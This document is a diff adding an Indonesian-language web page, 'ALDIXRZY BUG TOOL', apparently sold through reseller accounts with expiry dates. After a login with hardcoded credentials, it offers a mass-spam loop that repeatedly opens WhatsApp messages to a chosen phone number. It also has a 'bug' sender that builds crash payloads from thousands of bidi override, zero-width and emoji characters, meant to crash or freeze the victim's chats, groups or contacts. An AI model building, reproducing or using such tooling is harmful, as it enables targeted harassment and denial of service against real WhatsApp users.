@@ -1,0 +1,340 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>bug-vercal-app</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; font-family: 'Segoe UI', Arial, sans-serif; }
+        body { background: #0a0f2a; display: flex; justify-content: center; align-items: center; min-height: 100vh; padding: 20px; }
+        .container { max-width: 650px; width: 100%; background: #111827; border-radius: 28px; padding: 20px; border: 1px solid cyan; box-shadow: 0 0 20px rgba(0,255,255,0.3); }
+        h2, h3 { text-align: center; color: cyan; margin-bottom: 15px; }
+        input, select, button { width: 100%; padding: 12px; margin-bottom: 12px; border-radius: 40px; border: none; font-size: 14px; outline: none; }
+        input, select { background: #1f2937; color: white; border: 1px solid #374151; }
+        button { background: cyan; color: black; font-weight: bold; cursor: pointer; transition: 0.2s; }
+        button:hover { background: #00e5ff; transform: scale(0.98); }
+        .user-header { display: flex; justify-content: space-between; background: #0f172a; padding: 10px 18px; border-radius: 60px; margin-bottom: 20px; align-items: center; }
+        .reseller-area { background: #2d1f2a; border-left: 5px solid orange; padding: 18px; border-radius: 20px; margin-bottom: 20px; }
+        .member-list { background: #00000066; padding: 10px; border-radius: 16px; font-size: 12px; margin-top: 12px; max-height: 160px; overflow-y: auto; }
+        .bug-card { background: #0f172a; border-radius: 24px; padding: 18px; margin-bottom: 20px; border-left: 4px solid cyan; }
+        .flex { display: flex; gap: 12px; flex-wrap: wrap; }
+        .flex button { margin-bottom: 0; flex: 1; }
+        .danger { background: #dc2626; color: white; }
+        .warning { background: #f59e0b; color: black; }
+        .success { background: #10b981; color: white; }
+        .info { background: #3b82f6; color: white; }
+        .footer { font-size: 11px; text-align: center; margin-top: 15px; color: #aaa; }
+        .toast { position: fixed; bottom: 20px; left: 50%; transform: translateX(-50%); background: black; color: lime; padding: 10px 20px; border-radius: 30px; font-size: 13px; z-index: 9999; box-shadow: 0 0 10px cyan; }
+    </style>
+</head>
+<body>
+<div class="container">
+    <div id="loginPanel">
+        <h2>⚡ ALDIXRZY BUG TOOL ⚡</h2>
+        <input type="text" id="loginUsername" placeholder="Username" autocomplete="off">
+        <input type="password" id="loginPassword" placeholder="Password">
+        <button id="loginButton">LOGIN</button>
+    </div>
+
+    <div id="mainPanel" style="display: none;">
+        <div class="user-header">
+            <span id="displayUsername">-</span>
+            <button id="logoutButton" style="width: auto; padding: 5px 20px;">Logout</button>
+        </div>
+
+        <div id="resellerArea" style="display: none;" class="reseller-area">
+            <h3>🔧 BUAT AKUN MEMBER + EXPIRED</h3>
+            <input type="text" id="newMemberUser" placeholder="Username baru">
+            <input type="password" id="newMemberPass" placeholder="Password">
+            <select id="expiredSelect">
+                <option value="1m">1 Menit</option><option value="1h">1 Jam</option>
+                <option value="1d">1 Hari</option><option value="30d">30 Hari</option>
+                <option value="forever">Permanen</option>
+            </select>
+            <button id="createMemberBtn" class="success">CREATE MEMBER</button>
+            <div id="memberListContainer" class="member-list">📋 Daftar member akan muncul di sini</div>
+        </div>
+
+        <div class="bug-card">
+            <h3>📱 SPAM MASSAL</h3>
+            <input type="text" id="spamMessage" placeholder="Pesan spam" value="TEST BUG ALDIXRZY">
+            <div class="flex">
+                <input type="number" id="spamAmount" placeholder="Jumlah" value="3">
+                <input type="text" id="spamTargetNumber" placeholder="Nomor (62xxx)" value="628123456789">
+            </div>
+            <div class="flex">
+                <span>Delay (ms):</span>
+                <input type="range" id="spamDelayRange" min="100" max="3000" value="500" style="flex:1">
+                <span id="delayValue">500</span>
+            </div>
+            <div class="flex">
+                <button id="startSpamButton" class="danger">MULAI SPAM</button>
+                <button id="stopSpamButton" class="info">STOP</button>
+            </div>
+            <div>Terkirim: <span id="spamSentCount">0</span> x</div>
+        </div>
+
+        <div class="bug-card">
+            <h3>💀 KIRIM BUG OTOMATIS</h3>
+            <select id="bugType">
+                <option value="crash_chat">🔴 CRASH CHAT</option>
+                <option value="crash_group">👥 CRASH GRUP</option>
+                <option value="force_close">💀 FORCE CLOSE</option>
+                <option value="freeze_wa">❄️ FREEZE WA</option>
+                <option value="sticker_virus">🌀 VIRUS STIKER</option>
+                <option value="loop_pesan">♾️ LOOP PESAN</option>
+                <option value="crash_kontak">📞 CRASH KONTAK</option>
+                <option value="zero_width">⬜ ZERO WIDTH</option>
+                <option value="overflow_emoji">😈 OVERFLOW EMOJI</option>
+                <option value="custom">🎨 CUSTOM</option>
+            </select>
+            <div id="customPayloadContainer" style="display:none;">
+                <input type="text" id="customBugPayload" placeholder="Masukkan payload custom...">
+            </div>
+            <input type="text" id="bugTargetNumber" placeholder="Nomor target (62xxx)" value="628123456789">
+            <button id="sendBugButton" class="warning">🚀 KIRIM BUG</button>
+            <div style="font-size:12px; margin-top:10px; background:#0a1c12; padding:8px; border-radius:16px; text-align:center;">
+                ✅ Klik tombol, WhatsApp akan terbuka dengan pesan bug.
+            </div>
+        </div>
+        <div class="footer">© ALDIXRZY - Bug terkirim via WhatsApp</div>
+    </div>
+</div>
+
+<script>
+    let db = {};
+
+    function resetDatabase() {
+        let now = new Date();
+        let expire30 = new Date(now.getTime() + 30*24*60*60*1000).toISOString();
+        db = {
+            "reseller1": { password: "reseller123", role: "reseller", members: [] },
+            "member1": { password: "member123", role: "member", expired: expire30 }
+        };
+        localStorage.setItem("wa_bug_db_fix", JSON.stringify(db));
+    }
+
+    function loadDatabase() {
+        let stored = localStorage.getItem("wa_bug_db_fix");
+        if (stored) {
+            try {
+                db = JSON.parse(stored);
+                for (let u in db) {
+                    if (db[u].role === "reseller" && !db[u].members) db[u].members = [];
+                }
+            } catch(e) { resetDatabase(); }
+        } else { resetDatabase(); }
+    }
+
+    function saveDatabase() { localStorage.setItem("wa_bug_db_fix", JSON.stringify(db)); }
+
+    function doLogin(username, password) {
+        let user = db[username];
+        if (!user) return { success: false, message: "Username tidak ditemukan!" };
+        if (user.password !== password) return { success: false, message: "Password salah!" };
+        if (user.role === "member" && user.expired && new Date() > new Date(user.expired)) {
+            return { success: false, message: "Akun member sudah expired!" };
+        }
+        return { success: true, role: user.role, username: username };
+    }
+
+    function addMember(resellerName, newUsername, newPassword, expiredOption) {
+        let reseller = db[resellerName];
+        if (!reseller || reseller.role !== "reseller") return { success: false, message: "Hanya reseller!" };
+        if (!newUsername || !newPassword) return { success: false, message: "Isi semua field!" };
+        if (db[newUsername]) return { success: false, message: "Username sudah ada!" };
+        let expiredAt = null;
+        if (expiredOption !== "forever") {
+            let val = parseInt(expiredOption);
+            let now = new Date();
+            if (expiredOption.endsWith("m")) now.setMinutes(now.getMinutes() + val);
+            else if (expiredOption.endsWith("h")) now.setHours(now.getHours() + val);
+            else if (expiredOption.endsWith("d")) now.setDate(now.getDate() + val);
+            expiredAt = now.toISOString();
+        }
+        db[newUsername] = { password: newPassword, role: "member", expired: expiredAt, createdBy: resellerName };
+        if (!reseller.members) reseller.members = [];
+        reseller.members.push(newUsername);
+        saveDatabase();
+        let msg = `Member ${newUsername} dibuat. ${expiredAt ? "Expired: " + new Date(expiredAt).toLocaleString() : "Permanen"}`;
+        return { success: true, message: msg };
+    }
+
+    let currentUser = null, currentRole = null;
+    let spamIntervalId = null, spamCounter = 0;
+
+    const loginPanel = document.getElementById('loginPanel');
+    const mainPanel = document.getElementById('mainPanel');
+    const displayUsernameSpan = document.getElementById('displayUsername');
+    const resellerArea = document.getElementById('resellerArea');
+    const memberListContainer = document.getElementById('memberListContainer');
+
+    function showToast(msg, isError = false) {
+        let toast = document.createElement('div');
+        toast.className = 'toast';
+        toast.innerText = msg;
+        toast.style.background = isError ? '#8b0000' : '#0a2a2a';
+        document.body.appendChild(toast);
+        setTimeout(() => toast.remove(), 3000);
+    }
+
+    function refreshMemberList() {
+        if (currentRole !== 'reseller') return;
+        let members = db[currentUser]?.members || [];
+        if (members.length === 0) { memberListContainer.innerHTML = "📭 Belum ada member."; return; }
+        let html = "";
+        members.forEach(m => {
+            let data = db[m];
+            if (data) {
+                let status = data.expired ? (new Date(data.expired) > new Date() ? "✅ Aktif" : "❌ Expired") : "♾️ Permanen";
+                html += `<div style="border-bottom:1px solid #334155; padding:4px;">${m} - ${status}</div>`;
+            }
+        });
+        memberListContainer.innerHTML = html;
+    }
+
+    document.getElementById('loginButton').addEventListener('click', () => {
+        let usn = document.getElementById('loginUsername').value.trim();
+        let pwd = document.getElementById('loginPassword').value.trim();
+        if (!usn || !pwd) { showToast("Isi username dan password!", true); return; }
+        let result = doLogin(usn, pwd);
+        if (!result.success) { showToast(result.message, true); return; }
+        currentUser = result.username;
+        currentRole = result.role;
+        loginPanel.style.display = "none";
+        mainPanel.style.display = "block";
+        displayUsernameSpan.innerText = `${currentUser} (${currentRole})`;
+        if (currentRole === "reseller") {
+            resellerArea.style.display = "block";
+            refreshMemberList();
+        } else {
+            resellerArea.style.display = "none";
+        }
+        showToast(`Login berhasil! Selamat datang ${currentUser}`);
+    });
+
+    document.getElementById('logoutButton').addEventListener('click', () => {
+        if (spamIntervalId) clearInterval(spamIntervalId);
+        currentUser = null;
+        currentRole = null;
+        loginPanel.style.display = "block";
+        mainPanel.style.display = "none";
+        document.getElementById('loginUsername').value = "";
+        document.getElementById('loginPassword').value = "";
+        showToast("Logout berhasil");
+    });
+
+    document.getElementById('createMemberBtn').addEventListener('click', () => {
+        if (currentRole !== "reseller") { showToast("Anda bukan reseller!", true); return; }
+        let newUsn = document.getElementById('newMemberUser').value.trim();
+        let newPw = document.getElementById('newMemberPass').value.trim();
+        let expiredOpt = document.getElementById('expiredSelect').value;
+        if (!newUsn || !newPw) { showToast("Username dan password harus diisi!", true); return; }
+        let result = addMember(currentUser, newUsn, newPw, expiredOpt);
+        showToast(result.message, !result.success);
+        if (result.success) {
+            document.getElementById('newMemberUser').value = "";
+            document.getElementById('newMemberPass').value = "";
+            refreshMemberList();
+        }
+    });
+
+    // SPAM
+    const spamMsgInput = document.getElementById('spamMessage');
+    const spamAmountInput = document.getElementById('spamAmount');
+    const spamTargetInput = document.getElementById('spamTargetNumber');
+    const spamDelaySlider = document.getElementById('spamDelayRange');
+    const delayValueSpan = document.getElementById('delayValue');
+    const startSpamBtn = document.getElementById('startSpamButton');
+    const stopSpamBtn = document.getElementById('stopSpamButton');
+    const spamSentSpan = document.getElementById('spamSentCount');
+
+    spamDelaySlider.addEventListener('input', () => { delayValueSpan.innerText = spamDelaySlider.value; });
+
+    function sendWaMessage(number, message) {
+        let clean = number.replace(/[^0-9]/g, '');
+        if (!clean.startsWith('62')) clean = '62' + clean;
+        window.open(`https://wa.me/${clean}?text=${encodeURIComponent(message)}`, '_blank');
+    }
+
+    function startSpamProcess() {
+        if (spamIntervalId) { showToast("Spam sedang berjalan!", true); return; }
+        let msg = spamMsgInput.value.trim();
+        let count = parseInt(spamAmountInput.value);
+        let number = spamTargetInput.value.trim();
+        let delay = parseInt(spamDelaySlider.value);
+        if (!msg || !number || count < 1) { showToast("Lengkapi data!", true); return; }
+        spamCounter = 0;
+        spamSentSpan.innerText = "0";
+        let i = 0;
+        spamIntervalId = setInterval(() => {
+            if (i >= count) {
+                clearInterval(spamIntervalId);
+                spamIntervalId = null;
+                showToast(`Spam selesai, ${spamCounter} pesan terkirim`);
+                return;
+            }
+            sendWaMessage(number, msg);
+            spamCounter++;
+            spamSentSpan.innerText = spamCounter;
+            i++;
+        }, delay);
+        showToast(`Memulai spam ${count}x ke ${number}`);
+    }
+
+    function stopSpamProcess() {
+        if (spamIntervalId) { clearInterval(spamIntervalId); spamIntervalId = null; showToast("Spam dihentikan"); }
+        else showToast("Tidak ada spam berjalan", true);
+    }
+    startSpamBtn.addEventListener('click', startSpamProcess);
+    stopSpamBtn.addEventListener('click', stopSpamProcess);
+
+    // BUG
+    const bugTypeSelect = document.getElementById('bugType');
+    const customContainer = document.getElementById('customPayloadContainer');
+    const customPayloadInput = document.getElementById('customBugPayload');
+    const bugTargetNumber = document.getElementById('bugTargetNumber');
+    const sendBugBtn = document.getElementById('sendBugButton');
+
+    bugTypeSelect.addEventListener('change', () => {
+        customContainer.style.display = bugTypeSelect.value === 'custom' ? 'block' : 'none';
+    });
+
+    function generateBugPayload(type, customText) {
+        switch(type) {
+            case "crash_chat": return '‮⁦' + '‮'.repeat(500) + '⁩⁦' + '‍'.repeat(200);
+            case "crash_group": return '‭⁨' + '‮'.repeat(2000) + '‭⁩' + '￼'.repeat(100);
+            case "force_close": return '�'.repeat(10000);
+            case "freeze_wa": return '⃣'.repeat(3000) + '‍'.repeat(500);
+            case "sticker_virus": return '*️⃣*️⃣*️⃣'.repeat(300) + '⚠️VIRUS STIKER⚠️' + '🌀'.repeat(500);
+            case "loop_pesan": return 'PESAN LOOP '.repeat(200) + '⚠️LOOP⚠️';
+            case "crash_kontak": return '@'.repeat(5000);
+            case "zero_width": return '‌‍‌‍‌‍‌‍‌‍‌‍‌‍‌‍‌‍‌‍‌‍‌‍‌‍‌‍‌‍‌‍'.repeat(200);
+            case "overflow_emoji": return '😈'.repeat(2000) + '💀'.repeat(2000);
+            case "custom": return customText || "CUSTOM BUG PAYLOAD";
+            default: return "BUG DEFAULT";
+        }
+    }
+
+    function sendBugToWA(number, payload) {
+        let clean = number.replace(/[^0-9]/g, '');
+        if (!clean.startsWith('62')) clean = '62' + clean;
+        window.open(`https://wa.me/${clean}?text=${encodeURIComponent(payload)}`, '_blank');
+    }
+
+    sendBugBtn.addEventListener('click', () => {
+        if (!currentUser) { showToast("Login dulu!", true); return; }
+        let target = bugTargetNumber.value.trim();
+        let type = bugTypeSelect.value;
+        let custom = customPayloadInput.value;
+        if (!target) { showToast("Masukkan nomor target!", true); return; }
+        let payload = generateBugPayload(type, custom);
+        let bugName = bugTypeSelect.options[bugTypeSelect.selectedIndex].text;
+        sendBugToWA(target, payload);
+        showToast(`Mengirim ${bugName} ke ${target}... Buka WhatsApp.`);
+    });
+
+    loadDatabase();
+</script>
+</body>
+</html>
